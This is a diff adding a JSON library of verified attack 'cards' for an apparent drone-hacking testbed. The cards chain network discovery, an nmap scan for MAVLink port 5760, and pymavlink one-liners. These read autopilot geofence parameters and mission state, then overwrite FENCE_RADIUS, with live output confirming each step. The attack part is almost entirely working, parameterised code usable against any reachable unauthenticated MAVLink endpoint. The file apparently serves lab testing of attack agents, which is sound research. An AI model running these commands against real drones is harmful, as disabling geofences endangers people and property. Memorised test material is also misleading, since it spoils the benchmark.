@@ -1,0 +1,292 @@
+{
+  "schema_version": "1.0",
+  "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+  "note": "Every command_template below was executed in attacker-sidecar and returned exit=0 with the output named in expected_output_pattern. Nothing here was written from memory. MAVProxy is deliberately NOT an allowed binary: it has no non-interactive termination command, it bulk-downloads all 1383 parameters unasked, and its output ordering is not deterministic enough to parse.",
+  "cards": [
+    {
+      "card_id": "CTI-NET-01",
+      "category": "discovery",
+      "phase": "discovery",
+      "purpose": "Read the host's own interfaces and connected routes before assuming any target exists.",
+      "source_ref": "dockerfiles/attacker-sidecar.Dockerfile",
+      "source_anchor": "iproute2 (installed, pinned)",
+      "allowed_binary": "ip",
+      "parser_type": "json_route",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "ip -json route show",
+      "placeholders": [],
+      "expected_output_pattern": "JSON array with at least one connected route carrying dev and prefsrc",
+      "prerequisite_cards": [],
+      "next_candidate_cards": [
+        "CTI-NET-02"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "dockerfiles/attacker-sidecar.Dockerfile",
+        "file_sha256": "6299b844777e80044d176a1143d58058fd3966199d8ea09ba58bb35636ee6aef",
+        "binary_version": "iproute2-6.15.0",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "testbed_runtime_prerequisite",
+      "parser_prefix": null,
+      "timeout_seconds": 10,
+      "live_probe_evidence": {
+        "stdout_excerpt": "[{\"dst\":\"default\",\"gateway\":\"10.31.100.1\",\"dev\":\"eth0\",\"flags\":[]},{\"dst\":\"10.31.100.0/24\",\"dev\":\"eth0\",\"protocol\":\"kernel\",\"scope\":\"link\",\"prefsrc\":\"10.31.100.250\",\"flags\":[]}]",
+        "stdout_sha256": "bafb307661e1a474f1eaec6ca22666fa1fc65cb2791cbb65b19262eef6f12d09",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "4e193652cd218eb63caa173fa7dc4851875cb0831eb127c1b38f59cc6e23cf7f"
+    },
+    {
+      "card_id": "CTI-NET-02",
+      "category": "discovery",
+      "phase": "discovery",
+      "purpose": "Find hosts on an observed network that accept the flight-control service port.",
+      "source_ref": "refs/dvd_wiki/Drone-Discovery.md",
+      "source_anchor": "nmap <cidr> -p <ports>",
+      "allowed_binary": "nmap",
+      "parser_type": "nmap_xml",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "nmap -sT -Pn -p 5760 --open -oX - {cidr}",
+      "placeholders": [
+        "cidr"
+      ],
+      "expected_output_pattern": "nmaprun XML with one or more address elements having port 5760 state open",
+      "prerequisite_cards": [
+        "CTI-NET-01"
+      ],
+      "next_candidate_cards": [
+        "CTI-MAV-01"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Drone-Discovery.md",
+        "file_sha256": "2ac46a176b78ff4239b134189d402d64f184fb898c9b2928de1046ce5284c180",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": null,
+      "timeout_seconds": 120,
+      "live_probe_evidence": {
+        "stdout_excerpt": "<address addr=\"10.31.100.11\" addrtype=\"ipv4\"/> ... <port protocol=\"tcp\" portid=\"5760\"><state state=\"open\"",
+        "stdout_sha256": "9f724cd06aaf6b851d48af27046707fcd86b16c0cbaa4f597e2ba36fc5d737c0",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "b8b6a31c791120cdfc9d65149bc19781628651c183469b521698dfbd16b86c34"
+    },
+    {
+      "card_id": "CTI-MAV-01",
+      "category": "verification",
+      "phase": "verification",
+      "purpose": "Confirm an open port really speaks MAVLink, rather than inferring it from the port number.",
+      "source_ref": "refs/dvd_wiki/Parameter-Extraction.md",
+      "source_anchor": "Setup pymavlink",
+      "allowed_binary": "python",
+      "parser_type": "mavlink_endpoint",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "python -c \"from pymavlink import mavutil\nimport time\nm=mavutil.mavlink_connection('tcp:{target}:5760',source_system=200)\nt=time.time()\nwhile time.time()-t<15:\n    h=m.recv_match(type='HEARTBEAT',blocking=True,timeout=3)\n    if h and h.get_srcSystem() not in (200,255):\n        print('MAVLINK endpoint={target} sysid=%d comp=%d type=%d autopilot=%d'%(h.get_srcSystem(),h.get_srcComponent(),h.type,h.autopilot));break\"",
+      "placeholders": [
+        "target"
+      ],
+      "expected_output_pattern": "MAVLINK endpoint=<ip> sysid=<n> comp=<n> type=<n> autopilot=<n>",
+      "prerequisite_cards": [
+        "CTI-NET-02"
+      ],
+      "next_candidate_cards": [
+        "CTI-MAV-02",
+        "CTI-MIS-01"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Parameter-Extraction.md",
+        "file_sha256": "d9ff98653a7645404b0df22573c17f4230391350676f769760120f1fbfcde6b4",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": "MAVLINK ",
+      "timeout_seconds": 40,
+      "live_probe_evidence": {
+        "stdout_excerpt": "MAVLINK endpoint=10.31.100.11 sysid=1 comp=1 type=2 autopilot=3",
+        "stdout_sha256": "7bc6f08dcdb5d4d38c0e9fe509b8de7c07fcacbaae11419f67c50d2367fa35d6",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "8a0edc396891feead8927b7e4b4babb00ad5cfffff8e4dc5d8a7128fd6b6cc48"
+    },
+    {
+      "card_id": "CTI-MAV-02",
+      "category": "observation",
+      "phase": "observation",
+      "purpose": "Read one geofence parameter's current value from a confirmed endpoint.",
+      "source_ref": "refs/dvd_wiki/Parameter-Extraction.md",
+      "source_anchor": "FENCE_ENABLE parameter table",
+      "allowed_binary": "python",
+      "parser_type": "mavlink_param",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "python -c \"from pymavlink import mavutil\nimport time\nm=mavutil.mavlink_connection('tcp:{target}:5760',source_system=200)\nm.wait_heartbeat(timeout=15)\nm.mav.param_request_read_send(m.target_system,m.target_component,b'{param_id}',-1)\nt=time.time()\nwhile time.time()-t<10:\n    x=m.recv_match(type='PARAM_VALUE',blocking=True,timeout=2)\n    if x and x.param_id.strip('\\\\x00')=='{param_id}':\n        print('PARAM endpoint={target} sysid=%d param=%s value=%s'%(x.get_srcSystem(),x.param_id.strip('\\\\x00'),x.param_value));break\"",
+      "placeholders": [
+        "target",
+        "param_id"
+      ],
+      "expected_output_pattern": "PARAM endpoint=<ip> sysid=<n> param=<name> value=<float>",
+      "prerequisite_cards": [
+        "CTI-MAV-01"
+      ],
+      "next_candidate_cards": [
+        "CTI-MIS-01",
+        "CTI-IMP-01"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Parameter-Extraction.md",
+        "file_sha256": "d9ff98653a7645404b0df22573c17f4230391350676f769760120f1fbfcde6b4",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": "PARAM ",
+      "timeout_seconds": 40,
+      "live_probe_evidence": {
+        "stdout_excerpt": "PARAM endpoint=10.31.100.11 sysid=1 param=FENCE_RADIUS value=150.0",
+        "stdout_sha256": "c614a8dacb71b1113fd9a21d58095207ced0b0a9e3c388b2489250baa6a5b869",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "6c87a26f31504c1c1fbcd050651a20efcf53031dc109536a03b600f104a29a45"
+    },
+    {
+      "card_id": "CTI-MIS-01",
+      "category": "observation",
+      "phase": "observation",
+      "purpose": "Observe whether an endpoint holds tasking, without downloading or altering it.",
+      "source_ref": "refs/dvd_wiki/Mission-Extraction.md",
+      "source_anchor": "Request list of mission items",
+      "allowed_binary": "python",
+      "parser_type": "mavlink_mission",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "python -c \"from pymavlink import mavutil\nimport time\nm=mavutil.mavlink_connection('tcp:{target}:5760',source_system=200)\nm.wait_heartbeat(timeout=15)\nm.mav.mission_request_list_send(m.target_system,m.target_component)\nx=m.recv_match(type='MISSION_COUNT',blocking=True,timeout=10)\nprint('MISSION endpoint={target} sysid=%s count=%s'%(x.get_srcSystem() if x else 'null', x.count if x else 'null'))\"",
+      "placeholders": [
+        "target"
+      ],
+      "expected_output_pattern": "MISSION endpoint=<ip> sysid=<n|null> count=<n|null>",
+      "prerequisite_cards": [
+        "CTI-MAV-01"
+      ],
+      "next_candidate_cards": [
+        "CTI-MAV-02",
+        "CTI-IMP-01"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Mission-Extraction.md",
+        "file_sha256": "61f8c941d253e5e1e49e229cd01787f554facd785c47e88ea97049ea95360d33",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": "MISSION ",
+      "timeout_seconds": 40,
+      "live_probe_evidence": {
+        "stdout_excerpt": "MISSION endpoint=10.31.100.11 sysid=1 count=0",
+        "stdout_sha256": "b67750602f181147eeb5cc10f3d51dded203aefe5b93633d249d518735a627d9",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "49ce6a173ccc503ec3a080a2cc2789ae0d8b5f3cf385718eab1aff98b2cec567"
+    },
+    {
+      "card_id": "CTI-IMP-01",
+      "category": "impact",
+      "phase": "impact",
+      "purpose": "Change one geofence parameter and observe what the endpoint returns for it.",
+      "source_ref": "refs/dvd_wiki/Geofencing-Attack.md",
+      "source_anchor": "set_param(mav, 'FENCE_...', value)",
+      "allowed_binary": "python",
+      "parser_type": "mavlink_paramset",
+      "side_effect": "parameter_write",
+      "restore_required": true,
+      "command_template": "python -c \"from pymavlink import mavutil\nimport time\nm=mavutil.mavlink_connection('tcp:{target}:5760',source_system=200)\nm.wait_heartbeat(timeout=15)\nm.mav.param_set_send(m.target_system,m.target_component,b'{param_id}',{value},mavutil.mavlink.MAV_PARAM_TYPE_REAL32)\nt=time.time()\nwhile time.time()-t<10:\n    x=m.recv_match(type='PARAM_VALUE',blocking=True,timeout=2)\n    if x and x.param_id.strip('\\\\x00')=='{param_id}':\n        print('PARAMSET endpoint={target} sysid=%d param={param_id} requested={value} returned=%s'%(x.get_srcSystem(),x.param_value));break\"",
+      "placeholders": [
+        "target",
+        "param_id",
+        "value"
+      ],
+      "expected_output_pattern": "PARAMSET endpoint=<ip> sysid=<n> param=<name> requested=<float> returned=<float>",
+      "prerequisite_cards": [
+        "CTI-MAV-02"
+      ],
+      "next_candidate_cards": [
+        "CTI-VER-01"
+      ],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Geofencing-Attack.md",
+        "file_sha256": "88ca4bf4619479ba889d8b7e2a42897eb51d72e797422ed5eb4f9b52b1c167ae",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": "PARAMSET ",
+      "timeout_seconds": 40,
+      "live_probe_evidence": {
+        "stdout_excerpt": "PARAMSET endpoint=10.31.100.11 sysid=1 param=FENCE_RADIUS requested=88.0 returned=88.0",
+        "stdout_sha256": "72693b2029846acb9e0f3ebfe30e67f0f5ff42ed446f7d257e9111268d4b6739",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "23556db6bb2344d1f768278d7e49f222859ed4d9155bb6d991348a2f04749996"
+    },
+    {
+      "card_id": "CTI-VER-01",
+      "category": "verification",
+      "phase": "verification",
+      "purpose": "Re-read the same parameter several times to see whether what was reported holds.",
+      "source_ref": "refs/dvd_wiki/Parameter-Extraction.md",
+      "source_anchor": "parameter readback",
+      "allowed_binary": "python",
+      "parser_type": "mavlink_readback",
+      "side_effect": "none",
+      "restore_required": false,
+      "command_template": "python -c \"from pymavlink import mavutil\nimport time\nm=mavutil.mavlink_connection('tcp:{target}:5760',source_system=200)\nm.wait_heartbeat(timeout=15)\nvals=[]\nfor i in range({repeat}):\n    m.mav.param_request_read_send(m.target_system,m.target_component,b'{param_id}',-1)\n    t=time.time()\n    while time.time()-t<8:\n        x=m.recv_match(type='PARAM_VALUE',blocking=True,timeout=2)\n        if x and x.param_id.strip('\\\\x00')=='{param_id}':\n            vals.append(x.param_value);break\nprint('READBACK endpoint={target} param={param_id} values=%s consistent=%s'%(vals,len(set(vals))==1))\"",
+      "placeholders": [
+        "target",
+        "param_id",
+        "repeat"
+      ],
+      "expected_output_pattern": "READBACK endpoint=<ip> param=<name> values=[...] consistent=<bool>",
+      "prerequisite_cards": [
+        "CTI-IMP-01"
+      ],
+      "next_candidate_cards": [],
+      "executable": true,
+      "provenance": {
+        "file": "refs/dvd_wiki/Parameter-Extraction.md",
+        "file_sha256": "d9ff98653a7645404b0df22573c17f4230391350676f769760120f1fbfcde6b4",
+        "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e"
+      },
+      "source_commit": "61a67e02caa938f00db3aa1476320931215a3c1e",
+      "source_kind": "pinned_dvd_wiki",
+      "parser_prefix": "READBACK ",
+      "timeout_seconds": 60,
+      "live_probe_evidence": {
+        "stdout_excerpt": "READBACK endpoint=10.31.100.11 param=FENCE_RADIUS values=[88.0, 88.0, 88.0] consistent=True",
+        "stdout_sha256": "7be956ec7965584085d11d1bb755c18858856c72fd69f107868262cd4a7fb41f",
+        "exit_code": 0,
+        "vantage": "attacker-sidecar"
+      },
+      "sha256": "35a77341ab20c30c1450f8c5563d922635ea83b1b2f060e7194fb0e7abe7a299"
+    }
+  ],
+  "corpus_sha256": "9997f151a1d44ea9ec1f83d51bfec84cf3e8eb6d9a27c7ef9ba04dd7eb59527c",
+  "corpus_sha256_rule": "sha256 over json.dumps(cards, sort_keys=True) — excludes this field"
+}
